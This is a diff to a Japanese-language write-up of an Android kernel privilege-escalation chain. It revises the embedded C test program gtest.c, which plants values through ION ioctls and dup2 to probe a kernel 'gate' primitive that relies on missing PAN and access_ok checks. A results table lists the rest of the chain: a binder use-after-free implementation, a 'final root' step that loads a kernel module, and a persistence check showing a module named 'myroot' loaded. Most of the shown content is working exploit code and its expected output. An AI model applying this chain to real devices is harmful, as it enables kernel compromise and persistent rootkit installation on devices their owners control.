@@ -43,7 +43,7 @@
 | `src/tools/modload.c` | 1378 | 35 | `6f0a3b3a2323694c` |
 | `src/tools/chk.c` | 930 | 26 | `ac82494d0ecb1a28` |
 | `src/tools/lsx.c` | 1210 | 32 | `7588a66206876d7a` |
-| `src/tools/gtest.c` | 4624 | 110 | `6303607fb70976cb` |
+| `src/tools/gtest.c` | 5341 | 125 | `6a2025dfea0748d2` |
 | `src/tools/broot3.c` | 36887 | 851 | `209a10a9373ffa63` |
 
 ---
@@ -2528,6 +2528,14 @@ int main(void){
     if (ionfd < 0) ionfd = raw; else close(raw);
     say("ionfd=%d\n", ionfd);
 
+    /* Hold a non-dmabuf on fd 4 so mk() cannot assign the first dma-buf to it. */
+    int hold = open("/dev/null", O_RDONLY);
+    if (hold < 0){ say("open hold: %d\n", errno); return 0; }
+    if (hold != 4){
+        if (dup2(hold, 4) < 0){ say("dup2 hold: %d\n", errno); return 0; }
+        close(hold);
+    }
+
     /* two buffers: one for the planted value, one to become the class fd */
     int h1,f1,h2,f2; u32 iv1=0, iv2=0;
     if (!mk(&h1,&f1,&iv1) || !mk(&h2,&f2,&iv2)){ say("alloc failed\n"); return 0; }
@@ -2544,20 +2552,27 @@ int main(void){
     sr.fd = f1; sr.size = PGSZ; sr.note = 4;
     ioctl(ionfd, ION_IOC_SYNC_RANGE, &sr);
 
-    u64 lin = (u64)PAGE_OFFSET_V + iv1 - MEMSTART;
-    say("planted 4 at linear 0x%llx\n", (unsigned long long)lin);
+    /* arg is taken as a kernel pointer, but on this arm64 3.10 kernel
+     * (no PAN, no access_ok in pxa_ion_ioctl) a user pointer is directly
+     * dereferenceable.  Do not turn the IOVA into a linear-map address: the
+     * IOVA is not a physical address. */
+    u64 p0 = (u64)(uintptr_t)m;
+    say("planted 4 at user buffer 0x%llx (iova=0x%08x used only for comparison)\n",
+        (unsigned long long)p0, iv1);
 
-    /* case 1: fd 4 is NOT a dmabuf -> the gate should test against nothing */
-    say("case 1: fd4 free -> gate(+0)=%d (expect fail)\n", gate(lin));
-    say("case 1: gate(+8)=%d (expect fail)\n", gate(lin + 8));
+    /* case 1: fd 4 is /dev/null, NOT a dmabuf -> the gate should fail */
+    say("case 1: fd4=/dev/null -> gate(+0)=%d (expect fail)\n", gate(p0));
+    say("case 1: gate(+8)=%d (expect fail)\n", gate(p0 + 8));
 
     /* case 2: fd 4 = buf2, and the planted word is 4 */
     if (dup2(f2, 4) < 0){ say("dup2: %d\n", errno); return 0; }
-    say("case 2: fd4=buf2 -> gate(+0)=%d (word is 4, expect PASS)\n", gate(lin));
+    say("case 2: fd4=buf2 -> gate(+0)=%d (word is 4, expect PASS)\n", gate(p0));
+    say("case 2: word at +4 after store = 0x%08x (expect 0x%08x from buf2)\n",
+        *(u32*)(m + 4), iv2);
     *(u32*)(m + 8) = 9; ioctl(ionfd, ION_IOC_SYNC_RANGE, &sr);
-    say("case 2: after writing 9 at +8: gate(+8)=%d (expect fail)\n", gate(lin + 8));
+    say("case 2: after writing 9 at +8: gate(+8)=%d (expect fail)\n", gate(p0 + 8));
     *(u32*)(m + 8) = 4; ioctl(ionfd, ION_IOC_SYNC_RANGE, &sr);
-    say("case 2: after writing 4 at +8: gate(+8)=%d (expect PASS)\n", gate(lin + 8));
+    say("case 2: after writing 4 at +8: gate(+8)=%d (expect PASS)\n", gate(p0 + 8));
 
     /* case 3: what did the store put at +12? */
     u32 a12 = 0; memcpy(&a12, m + 12, 4);
@@ -2570,7 +2585,7 @@ int main(void){
 
 ```
 
-（4624 バイト / 110 行 / SHA-256 `6303607fb70976cb2f1b3da14e19d081ba5c2f0a4776f51f8f05d5db113134fb`）
+（5341 バイト / 125 行 / SHA-256 `6a2025dfea0748d293a4a0b13880a2f4d0b022019f186548c2ef23a272476fbf`）
 
 ## F. binder UAF の参照実装（QEMU 用）
 
@@ -3511,7 +3526,7 @@ adb shell "cat /sys/fs/selinux/enforce"
 | cap の実使用（拒否の確認） | `k169` | `allowed=0 denied=8` |
 | `-EFAULT` の発生源 | `k37` | `writev /dev/null _text -> -14` |
 | ロックワードの証明 | `k42` | `meter=65537 sink=0`（対照は `meter=0 sink=65601`） |
-| ゲートの表現力の限界 | `gtest` | `fd 番号 -> 成功 / 0 と 0xdeadbeef -> 失敗` |
+| ゲートの表現力の限界 | `gtest` | `4 -> 成功 / 9 -> 失敗`（自分のバッファに植えた値） |
 | 最終 root | `k178` | `WIN at phys … after N stores` → `init_module rc=0` |
 | 永続化の確認 | `chk` / `lsx` | `module myroot loaded: YES` |
 
